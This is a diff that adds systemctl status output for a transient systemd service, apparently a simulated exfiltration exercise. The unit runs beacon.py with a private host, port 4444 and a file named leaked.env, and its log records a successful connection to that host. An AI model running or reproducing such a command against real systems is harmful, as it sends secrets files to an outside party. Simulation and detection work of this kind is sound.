@@ -1,0 +1,13 @@
+● yoe-sim-exfil.service - /usr/bin/python3 /opt/yoe-sim/beacon.py 172.29.9.31 4444 /opt/yoe-sim/leaked.env
+     Loaded: loaded (/run/systemd/transient/yoe-sim-exfil.service; transient)
+  Transient: yes
+     Active: active (running) since Sun 2026-12-13 12:27:49 UTC; 17s ago
+   Main PID: 42008 (python3)
+      Tasks: 1 (limit: 2317)
+     Memory: 4.9M (peak: 5.2M)
+        CPU: 29ms
+     CGroup: /system.slice/yoe-sim-exfil.service
+             └─42008 /usr/bin/python3 /opt/yoe-sim/beacon.py 172.29.9.31 4444 /opt/yoe-sim/leaked.env
+
+Dec 13 12:27:49 app-2-32235033 systemd[1]: Started yoe-sim-exfil.service - /usr/bin/python3 /opt/yoe-sim/beacon.py 172.29.9.31 4444 /opt/yoe-sim/leaked.env.
+Dec 13 12:27:49 app-2-32235033 python3[42008]: 2026-12-13T12:27:49.108457+00:00 connected 172.29.9.31:4444
